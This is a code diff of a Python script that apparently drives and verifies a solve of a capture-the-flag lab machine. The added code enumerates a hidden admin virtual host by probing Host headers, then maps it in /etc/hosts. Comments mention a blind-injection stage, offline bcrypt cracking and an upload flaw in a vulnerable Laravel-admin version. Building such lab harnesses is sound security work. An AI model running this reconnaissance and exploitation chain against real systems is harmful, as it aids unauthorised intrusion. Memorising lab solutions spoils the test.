@@ -5,14 +5,17 @@ import bcrypt
 import os
 import re
 import subprocess
+import socket
 import tempfile
 import time
 import uuid
 
 import requests
 
+TARGET_IP = os.environ.get("TARGET_IP") or socket.gethostbyname("usage.trytopwn.test")
 MAIN = "http://usage.trytopwn.test"
-ADMIN = "http://admin.usage.trytopwn.test"
+EXPECTED_ADMIN_HOST = "admin.usage.trytopwn.test"
+ADMIN = None
 EXPECTED_DB = os.environ["EXPECTED_DB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
@@ -22,7 +25,6 @@ if STAGE not in {"blind", "avatar", "integrated", "listfile"}:
 session = requests.Session()
 session.trust_env = False
 # Player network must not reach database, X Protocol, PHP-FPM or Monit.
-import socket
 for blocked_port in (3306, 33060, 9000, 2812):
     try:
         socket.create_connection(("usage.trytopwn.test", blocked_port), timeout=1).close()
@@ -60,6 +62,47 @@ def run(cmd, timeout=25, allowed_codes=(0,)):
             "\nstderr=" + result.stderr[-1200:]
         )
     return result.stdout + result.stderr
+
+# Start from the literal target IP. The default vhost must redirect to the
+# documented public hostname; no admin hostname is preconfigured in DNS.
+ip_entry = session.get("http://" + TARGET_IP + "/", allow_redirects=False, timeout=15)
+assert ip_entry.status_code == 301 and ip_entry.headers.get("Location") == MAIN + "/"
+print("PASS: literal target IP:80 redirects to the documented public site", flush=True)
+
+# Discover the separate admin vhost by probing Host values against the same
+# target IP. Only after a real login page is found is the hostname mapped.
+def discover_admin_vhost():
+    unknown = session.get(
+        "http://" + TARGET_IP + "/auth/login",
+        headers={"Host": "unknown.usage.trytopwn.test"},
+        allow_redirects=False,
+        timeout=15,
+    )
+    assert unknown.status_code == 301 and unknown.headers.get("Location", "").startswith(MAIN)
+    discovered = None
+    for prefix in ("portal", "admin", "manage", "dev", "staging", "internal"):
+        candidate = prefix + ".usage.trytopwn.test"
+        response = session.get(
+            "http://" + TARGET_IP + "/auth/login",
+            headers={"Host": candidate},
+            allow_redirects=False,
+            timeout=15,
+        )
+        if response.status_code == 200 and 'name="username"' in response.text:
+            discovered = candidate
+            break
+    assert discovered == EXPECTED_ADMIN_HOST, ("admin vhost discovery failed", discovered)
+    try:
+        socket.gethostbyname(discovered)
+    except OSError:
+        pass
+    else:
+        raise AssertionError("hidden admin vhost was pre-resolved before discovery")
+    with open("/etc/hosts", "a", encoding="utf-8") as hosts:
+        hosts.write("\\n" + TARGET_IP + "\\t" + discovered + "\\n")
+    assert socket.gethostbyname(discovered) == TARGET_IP
+    print("PASS: Host enumeration discovers the admin vhost before adding its hosts mapping", flush=True)
+    return "http://" + discovered
 
 # Discover the ordinary application and create a real account through its form.
 home = session.get(MAIN + "/", timeout=15)
@@ -172,6 +215,7 @@ print("PASS: cracked the recovered bcrypt hash offline", flush=True)
 
 # Authenticate to the real vulnerable Laravel-admin 1.8.19 package and use
 # its native AuthController profile setting form / Image field.
+ADMIN = discover_admin_vhost()
 admin_session = requests.Session()
 admin_session.trust_env = False
 login_page = admin_session.get(ADMIN + "/auth/login", timeout=15)
